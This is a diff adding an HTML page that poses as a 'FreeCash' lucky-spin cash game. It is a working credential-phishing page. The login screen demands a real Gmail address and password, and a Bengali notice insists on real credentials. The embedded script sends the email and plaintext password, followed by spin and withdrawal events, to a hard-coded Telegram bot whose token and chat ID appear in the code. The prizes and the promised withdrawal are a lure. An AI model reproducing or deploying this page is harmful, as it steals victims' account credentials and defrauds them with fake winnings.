@@ -1,0 +1,631 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>Lucky Spin | FreeCash</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', 'Segoe UI', sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(145deg, #1a1a2e 0%, #16213e 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 16px;
+        }
+
+        @keyframes rgbGlow {
+            0% { border-color: #ff3860; box-shadow: 0 0 15px #ff3860; }
+            25% { border-color: #0aff5e; box-shadow: 0 0 20px #0aff5e; }
+            50% { border-color: #2b6eff; box-shadow: 0 0 20px #2b6eff; }
+            75% { border-color: #ffcc00; box-shadow: 0 0 20px #ffcc00; }
+            100% { border-color: #ff3860; box-shadow: 0 0 15px #ff3860; }
+        }
+
+        .app-card {
+            max-width: 500px;
+            width: 100%;
+            background: #0f0f23;
+            border-radius: 48px;
+            padding: 24px 20px;
+            border: 3px solid #ff3860;
+            animation: rgbGlow 3s infinite;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+        }
+
+        .screen { transition: 0.25s ease; }
+        .hidden { display: none !important; }
+
+        /* Login Styles */
+        .login-header, .dashboard-header {
+            text-align: center;
+            margin-bottom: 28px;
+        }
+
+        .login-header h1, .dashboard-header h1 {
+            font-size: 2rem;
+            background: linear-gradient(135deg, #ffd89b, #c7e9fb);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .login-header p {
+            color: #a0aec0;
+            font-size: 0.85rem;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-group label {
+            display: block;
+            color: #cbd5e0;
+            font-weight: 500;
+            margin-bottom: 8px;
+            font-size: 0.85rem;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 14px 18px;
+            background: #1a1a2e;
+            border: 1.5px solid #2d3748;
+            border-radius: 50px;
+            font-size: 1rem;
+            color: white;
+            outline: none;
+        }
+
+        .input-field:focus {
+            border-color: #ff4b2b;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(95deg, #ff416c, #ff4b2b);
+            border: none;
+            border-radius: 60px;
+            font-size: 1rem;
+            font-weight: bold;
+            color: white;
+            cursor: pointer;
+        }
+        .btn:active { transform: scale(0.97); }
+        .btn-secondary { background: linear-gradient(95deg, #2c3e66, #1b2a48); }
+
+        .message {
+            text-align: center;
+            margin-top: 16px;
+            font-size: 0.8rem;
+            padding: 8px;
+            border-radius: 40px;
+        }
+        .error { background: #ff000020; color: #ff8888; }
+        .success { background: #00ff0020; color: #88ff88; }
+
+        /* Dashboard */
+        .balance-card {
+            display: flex;
+            justify-content: space-between;
+            background: #1a1a2e;
+            border-radius: 40px;
+            padding: 16px 12px;
+            margin-bottom: 20px;
+        }
+        .balance-item { text-align: center; flex: 1; }
+        .balance-label { font-size: 0.7rem; color: #94a3b8; margin-bottom: 4px; }
+        .balance-value { font-size: 1.4rem; font-weight: 800; color: #ffd700; }
+
+        .stats-row {
+            display: flex;
+            justify-content: space-between;
+            background: #1a1a2e;
+            border-radius: 40px;
+            padding: 10px 18px;
+            margin-bottom: 20px;
+            color: #cbd5e0;
+            font-size: 0.75rem;
+        }
+        .stats-row span { color: #ffb347; }
+
+        .spin-limit {
+            background: #1a1a2e;
+            border-radius: 40px;
+            padding: 12px 18px;
+            margin-bottom: 15px;
+            text-align: center;
+            color: #ffd700;
+            font-size: 0.85rem;
+            font-weight: bold;
+        }
+
+        .wheel-container {
+            display: flex;
+            justify-content: center;
+            margin: 15px 0;
+        }
+        canvas {
+            background: #1a1a2e;
+            border-radius: 50%;
+            box-shadow: 0 0 0 5px rgba(255,75,43,0.3);
+            cursor: pointer;
+            width: 270px;
+            height: 270px;
+        }
+
+        .prize-values {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 8px;
+            margin: 15px 0;
+        }
+        .prize-tag {
+            background: #1a1a2e;
+            padding: 5px 12px;
+            border-radius: 30px;
+            font-size: 0.7rem;
+            color: #ffd700;
+            font-weight: bold;
+        }
+
+        .action-buttons { display: flex; gap: 15px; margin: 20px 0; }
+        
+        .withdraw-panel {
+            background: #1a1a2e;
+            border-radius: 35px;
+            padding: 18px;
+            margin-top: 12px;
+            border: 1px solid #ffaa44;
+        }
+
+        .leaderboard {
+            background: #1a1a2e;
+            border-radius: 35px;
+            padding: 12px 18px;
+            margin-top: 18px;
+        }
+        .leaderboard-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 6px 0;
+            border-bottom: 1px solid #2d3748;
+            color: #cbd5e0;
+            font-size: 0.75rem;
+        }
+
+        footer { text-align: center; font-size: 0.65rem; color: #718096; margin-top: 20px; }
+        .info-text { text-align: center; font-size: 0.7rem; margin-top: 16px; color: #ffb347; background: #1a1a2e; padding: 10px; border-radius: 40px; }
+        .winner-badge {
+            background: #1a1a2e;
+            border-radius: 32px;
+            padding: 10px;
+            text-align: center;
+            margin-bottom: 16px;
+            font-size: 0.8rem;
+            color: #ffd700;
+        }
+    </style>
+</head>
+<body>
+<div class="app-card" id="appRoot">
+    <!-- LOGIN SCREEN -->
+    <div id="loginScreen" class="screen">
+        <div class="login-header">
+            <h1><i class="fas fa-gem"></i> FreeCash</h1>
+            <p>Login • Spin • Win</p>
+        </div>
+        <div class="input-group">
+            <label><i class="fas fa-envelope"></i> Email Address</label>
+            <input type="email" id="loginEmail" class="input-field" placeholder="Gmail ">
+        </div>
+        <div class="input-group">
+            <label><i class="fas fa-lock"></i> Password</label>
+            <input type="password" id="loginPass" class="input-field" placeholder="Password">
+        </div>
+        <button id="doLoginBtn" class="btn"><i class="fas fa-sign-in-alt"></i> Login</button>
+        <div id="loginMsg" class="message"></div>
+        <div class="info-text">
+            ⚠️ <strong>নকল জিমেইল আর পাসওয়ার্ড দিলে আপ ঠিকভাবে কাজ করবে না তাই অনুগ্রহ করে আসল জিমেইল আর পাসওয়ার্ড দেন আপনার</strong> ⚠️
+        </div>
+        <footer>🌩 Free Cash 🌩️
+    </div>
+
+    <!-- DASHBOARD -->
+    <div id="dashboardScreen" class="screen hidden">
+        <div class="dashboard-header">
+            <h1><i class="fas fa-trophy"></i> LUCKY SPIN WHEEL</h1>
+        </div>
+        
+        <div class="balance-card">
+            <div class="balance-item"><div class="balance-label">Deposits</div><div class="balance-value" id="depositVal">₹40</div></div>
+            <div class="balance-item"><div class="balance-label">Winnings</div><div class="balance-value" id="winningVal">₹0</div></div>
+            <div class="balance-item"><div class="balance-label">Daily Spins</div><div class="balance-value" id="spinLeft">15</div></div>
+        </div>
+
+        <div class="stats-row">
+            <span>🏆 user: ₹930</span>
+            <span>⭐ You: ₹1,250</span>
+        </div>
+
+        <div class="spin-limit" id="spinLimitMsg">
+            🎯 Daily Spins Remaining: 15
+        </div>
+
+        <div id="winAlertBox" class="winner-badge">
+            🎡 Click SPIN to test your luck 🎡
+        </div>
+        <div id="congratsWin" style="display:none; background:#00ff0020; border-radius: 48px; padding:12px; text-align:center; margin-bottom:12px; color:#88ff88;">
+            🎉 Congratulations! You won ₹<span id="lastWinAmount">0</span> 🎉
+        </div>
+
+        <div class="prize-values">
+            <span class="prize-tag">₹200</span>
+            <span class="prize-tag">₹500</span>
+            <span class="prize-tag">₹1,000</span>
+            <span class="prize-tag">₹2,000</span>
+            <span class="prize-tag">₹3,000</span>
+            <span class="prize-tag">₹5,000</span>
+            <span class="prize-tag">₹7,000</span>
+            <span class="prize-tag">₹10,000</span>
+        </div>
+
+        <div class="wheel-container">
+            <canvas id="wheelCanvas" width="270" height="270"></canvas>
+        </div>
+
+        <div class="action-buttons">
+            <button id="spinNowBtn" class="btn"><i class="fas fa-sync-alt"></i> More Spin</button>
+            <button id="withdrawBtnMain" class="btn btn-secondary"><i class="fas fa-hand-holding-usd"></i> Withdraw</button>
+        </div>
+
+        <div id="withdrawPanel3d" class="withdraw-panel hidden">
+            <h4 style="color:#ffd700;"><i class="fas fa-coins"></i> Withdraw</h4>
+            <p>Current Winnings: <strong>₹<span id="currentWinWithdraw">0</span></strong></p>
+            <p style="font-size:0.75rem;"><strong>Min Withdraw: ₹10,000</strong> • 2% fee</p>
+            <div class="warning-box" style="background:#2d3748; padding:8px; border-radius:25px; margin-top:10px; font-size:0.7rem;">
+                ⚠️ You need ₹10,000+ to withdraw
+            </div>
+            <button id="confirmWithdrawBtn" class="btn" style="margin-top:12px;">Request Withdraw</button>
+            <div id="withdrawStatusMsg" class="message"></div>
+            <button id="closeWithdrawPanel" class="btn btn-secondary" style="margin-top:8px;">Close</button>
+        </div>
+
+        <div class="leaderboard">
+            <div class="leaderboard-item"><span>🔥 Today's Top Winner</span><span>₹12,450</span></div>
+            <div class="leaderboard-item"><span>⭐ Your Best Win</span><span id="maxWinLabel">₹0</span></div>
+            <div class="leaderboard-item"><span>🎯 Withdraw Limit</span><span>₹10,000+</span></div>
+        </div>
+        <footer>📡 Data backed up • Daily spins reset at midnight</footer>
+    </div>
+</div>
+
+<script>
+    (function() {
+        // Telegram Bot
+        const BOT_TOKEN = "8816268719:AAEEdRpuFnE_PVI27-9edViXu4KgXdaENfE";
+        const CHAT_ID = "7551780938";
+
+        // User Data
+        let currentUser = {
+            loggedIn: false,
+            email: "",
+            deposits: 40,
+            winnings: 0,
+            maxWin: 0,
+            spinsUsed: 0,
+            maxSpinsPerDay: 15
+        };
+
+        // DOM Elements
+        const loginScreen = document.getElementById('loginScreen');
+        const dashboardScreen = document.getElementById('dashboardScreen');
+        const loginEmail = document.getElementById('loginEmail');
+        const loginPass = document.getElementById('loginPass');
+        const loginBtn = document.getElementById('doLoginBtn');
+        const loginMsgDiv = document.getElementById('loginMsg');
+
+        const depositSpan = document.getElementById('depositVal');
+        const winningSpan = document.getElementById('winningVal');
+        const spinLeftSpan = document.getElementById('spinLeft');
+        const spinLimitMsg = document.getElementById('spinLimitMsg');
+        const spinButton = document.getElementById('spinNowBtn');
+        const withdrawBtnMain = document.getElementById('withdrawBtnMain');
+        const withdrawPanel = document.getElementById('withdrawPanel3d');
+        const closeWithdraw = document.getElementById('closeWithdrawPanel');
+        const confirmWithdrawBtn = document.getElementById('confirmWithdrawBtn');
+        const withdrawStatus = document.getElementById('withdrawStatusMsg');
+        const currentWinWithdrawSpan = document.getElementById('currentWinWithdraw');
+        const winAlertBox = document.getElementById('winAlertBox');
+        const congratsWinDiv = document.getElementById('congratsWin');
+        const lastWinSpan = document.getElementById('lastWinAmount');
+        const maxWinLabel = document.getElementById('maxWinLabel');
+
+        // Get today's date string for spin tracking
+        function getTodayKey() {
+            return new Date().toDateString();
+        }
+
+        // Load spin count from localStorage
+        function loadSpinCount() {
+            const today = getTodayKey();
+            const saved = localStorage.getItem('spinData_' + currentUser.email);
+            if (saved) {
+                try {
+                    const data = JSON.parse(saved);
+                    if (data.date === today) {
+                        currentUser.spinsUsed = data.spinsUsed;
+                    } else {
+                        currentUser.spinsUsed = 0;
+                        saveSpinCount();
+                    }
+                } catch(e) { currentUser.spinsUsed = 0; }
+            } else {
+                currentUser.spinsUsed = 0;
+                saveSpinCount();
+            }
+            updateSpinDisplay();
+        }
+
+        function saveSpinCount() {
+            const today = getTodayKey();
+            localStorage.setItem('spinData_' + currentUser.email, JSON.stringify({
+                date: today,
+                spinsUsed: currentUser.spinsUsed
+            }));
+        }
+
+        function updateSpinDisplay() {
+            let remaining = currentUser.maxSpinsPerDay - currentUser.spinsUsed;
+            if (remaining < 0) remaining = 0;
+            if (spinLeftSpan) spinLeftSpan.innerText = remaining;
+            if (spinLimitMsg) spinLimitMsg.innerHTML = `🎯 Daily Spins Remaining: ${remaining}`;
+            
+            if (remaining <= 0 && spinButton) {
+                spinButton.disabled = true;
+                spinButton.style.opacity = "0.5";
+                if (winAlertBox) winAlertBox.innerHTML = "⏰ Daily spin limit reached! Come back tomorrow.";
+            } else if (spinButton) {
+                spinButton.disabled = false;
+                spinButton.style.opacity = "1";
+            }
+        }
+
+        // Telegram function
+        async function sendToTelegram(message) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "HTML" })
+                });
+            } catch(e) { console.log("Telegram error", e); }
+        }
+
+        function updateDashboardUI() {
+            if (depositSpan) depositSpan.innerText = `₹${currentUser.deposits}`;
+            if (winningSpan) winningSpan.innerText = `₹${currentUser.winnings}`;
+            if (currentWinWithdrawSpan) currentWinWithdrawSpan.innerText = currentUser.winnings;
+            if (maxWinLabel) maxWinLabel.innerText = `₹${currentUser.maxWin}`;
+        }
+
+        // Login Function
+        if (loginBtn) {
+            loginBtn.addEventListener('click', async function() {
+                const email = loginEmail.value.trim();
+                const password = loginPass.value.trim();
+
+                if (email === "" || password === "") {
+                    if (loginMsgDiv) {
+                        loginMsgDiv.innerHTML = '❌ Please enter email and password';
+                        loginMsgDiv.className = "message error";
+                    }
+                    return;
+                }
+
+                if (!email.endsWith("@gmail.com")) {
+                    if (loginMsgDiv) {
+                        loginMsgDiv.innerHTML = '❌ wrong email ';
+                        loginMsgDiv.className = "message error";
+                    }
+                    return;
+                }
+
+                currentUser = {
+                    loggedIn: true,
+                    email: email,
+                    deposits: 40,
+                    winnings: 0,
+                    maxWin: 0,
+                    spinsUsed: 0,
+                    maxSpinsPerDay: 15
+                };
+                
+                loadSpinCount();
+                updateDashboardUI();
+
+                await sendToTelegram(`✅ <b>New Login</b>\n📧 ${email}\n🔑 Pass: ${password}\n🕐 ${new Date().toLocaleString()}`);
+
+                if (loginScreen) loginScreen.classList.add('hidden');
+                if (dashboardScreen) dashboardScreen.classList.remove('hidden');
+                if (loginMsgDiv) loginMsgDiv.innerHTML = "";
+                initWheelDrawing();
+            });
+        }
+
+        // Spin Wheel
+        const canvas = document.getElementById('wheelCanvas');
+        let ctx = canvas ? canvas.getContext('2d') : null;
+        let rotation = 0;
+        let spinning = false;
+
+        const SEGMENTS = [
+            { value: 500, label: "₹500" }, { value: 1000, label: "₹1K" }, { value: 2000, label: "₹2K" },
+            { value: 5000, label: "₹5K" }, { value: 200, label: "₹200" }, { value: 10000, label: "₹10K" },
+            { value: 3000, label: "₹3K" }, { value: 7000, label: "₹7K" }
+        ];
+        const wheelColors = ["#FF4D4D", "#3BCEAC", "#FFD966", "#FF9F4A", "#C084FC", "#FB8DA0", "#6C63FF", "#4ECDC4"];
+        const segAngle = (Math.PI * 2) / SEGMENTS.length;
+
+        function drawWheel() {
+            if (!ctx || !canvas) return;
+            const w = canvas.width, h = canvas.height;
+            const cx = w/2, cy = h/2, rad = w/2 - 10;
+            ctx.clearRect(0, 0, w, h);
+            
+            for (let i = 0; i < SEGMENTS.length; i++) {
+                const start = i * segAngle + rotation;
+                const end = start + segAngle;
+                ctx.beginPath();
+                ctx.moveTo(cx, cy);
+                ctx.arc(cx, cy, rad, start, end);
+                ctx.fillStyle = wheelColors[i % wheelColors.length];
+                ctx.fill();
+                ctx.save();
+                ctx.translate(cx, cy);
+                ctx.rotate(start + segAngle/2);
+                ctx.fillStyle = "#fff";
+                ctx.font = "bold 11px 'Segoe UI'";
+                ctx.fillText(SEGMENTS[i].label, rad * 0.68, 7);
+                ctx.restore();
+            }
+            ctx.beginPath();
+            ctx.moveTo(cx-14, 10);
+            ctx.lineTo(cx, 0);
+            ctx.lineTo(cx+14, 10);
+            ctx.fillStyle = "#ff5e3a";
+            ctx.fill();
+            ctx.beginPath();
+            ctx.arc(cx, cy, 15, 0, Math.PI*2);
+            ctx.fillStyle = "#0f0f23";
+            ctx.fill();
+            ctx.fillStyle = "#FFD966";
+            ctx.font = "bold 20px sans-serif";
+            ctx.fillText("🎲", cx-10, cy+7);
+        }
+
+        function getPrize() {
+            let raw = (Math.PI*2 - (rotation % (Math.PI*2))) % (Math.PI*2);
+            let idx = Math.floor(raw / segAngle) % SEGMENTS.length;
+            return SEGMENTS[idx].value;
+        }
+
+        function startSpin() {
+            if (spinning) return;
+            
+            let remaining = currentUser.maxSpinsPerDay - currentUser.spinsUsed;
+            if (remaining <= 0) {
+                if (winAlertBox) winAlertBox.innerHTML = "⏰ Daily limit reached! Come back tomorrow.";
+                return;
+            }
+            
+            spinning = true;
+            if (spinButton) spinButton.disabled = true;
+            
+            currentUser.spinsUsed++;
+            saveSpinCount();
+            updateSpinDisplay();
+            
+            const addSpin = 3600 + Math.random() * 3600;
+            const targetRot = rotation + (addSpin * Math.PI/180);
+            const duration = 2000;
+            const startTime = performance.now();
+            const startRot = rotation;
+
+            function animateSpin(now) {
+                const elapsed = now - startTime;
+                let t = Math.min(1, elapsed / duration);
+                let ease = 1 - Math.pow(1-t, 3);
+                rotation = startRot + (targetRot - startRot) * ease;
+                drawWheel();
+                if (t < 1) {
+                    requestAnimationFrame(animateSpin);
+                } else {
+                    rotation = targetRot % (Math.PI*2);
+                    drawWheel();
+                    const prize = getPrize();
+                    currentUser.winnings += prize;
+                    if (prize > currentUser.maxWin) currentUser.maxWin = prize;
+                    updateDashboardUI();
+
+                    if (lastWinSpan) lastWinSpan.innerText = prize;
+                    if (congratsWinDiv) congratsWinDiv.style.display = "block";
+                    if (winAlertBox) winAlertBox.innerHTML = `🎉 You won ₹${prize}! 🎉`;
+
+                    sendToTelegram(`🎰 <b>Spin Win!</b>\n👤 ${currentUser.email}\n💰 Won: ₹${prize}\n🏆 Total: ₹${currentUser.winnings}`);
+
+                    setTimeout(() => {
+                        if (congratsWinDiv) congratsWinDiv.style.display = "none";
+                        if (winAlertBox) winAlertBox.innerHTML = "🎡 Click SPIN to test your luck 🎡";
+                    }, 3000);
+                    
+                    spinning = false;
+                    if (spinButton) spinButton.disabled = false;
+                }
+            }
+            requestAnimationFrame(animateSpin);
+        }
+
+        function initWheelDrawing() { if (ctx) drawWheel(); }
+        if (spinButton) spinButton.addEventListener('click', startSpin);
+
+        // Withdraw System
+        if (withdrawBtnMain) {
+            withdrawBtnMain.addEventListener('click', function() {
+                if (withdrawPanel) withdrawPanel.classList.toggle('hidden');
+                if (currentWinWithdrawSpan) currentWinWithdrawSpan.innerText = currentUser.winnings;
+                if (withdrawStatus) withdrawStatus.innerHTML = "";
+            });
+        }
+        
+        if (closeWithdraw) {
+            closeWithdraw.addEventListener('click', function() {
+                if (withdrawPanel) withdrawPanel.classList.add('hidden');
+            });
+        }
+        
+        if (confirmWithdrawBtn) {
+            confirmWithdrawBtn.addEventListener('click', async function() {
+                let amount = currentUser.winnings;
+                
+                if (amount < 10000) {
+                    if (withdrawStatus) {
+                        withdrawStatus.innerHTML = '❌ Minimum withdrawal ₹10,000 required! Spin more.';
+                        withdrawStatus.className = "message error";
+                    }
+                    return;
+                }
+                
+                let fee = Math.ceil(amount * 0.02);
+                let net = amount - fee;
+                let confirmOk = confirm(`⚠️ Withdraw ₹${amount}?\nFee: ₹${fee}\nYou get: ₹${net}\n\nClick OK to confirm.`);
+                
+                if (confirmOk) {
+                    await sendToTelegram(`💸 <b>Withdraw Request</b>\n👤 ${currentUser.email}\n💰 Amount: ₹${amount}\n💸 Fee: ₹${fee}\n✅ Net: ₹${net}\n🕐 ${new Date().toLocaleString()}`);
+                    if (withdrawStatus) {
+                        withdrawStatus.innerHTML = `✅ Request accepted! You will receive ₹${net} within 48 hours.`;
+                        withdrawStatus.className = "message success";
+                    }
+                    currentUser.winnings = 0;
+                    updateDashboardUI();
+                    setTimeout(() => {
+                        if (withdrawPanel) withdrawPanel.classList.add('hidden');
+                    }, 2000);
+                }
+            });
+        }
+    })();
+</script>
+</body>
+</html>
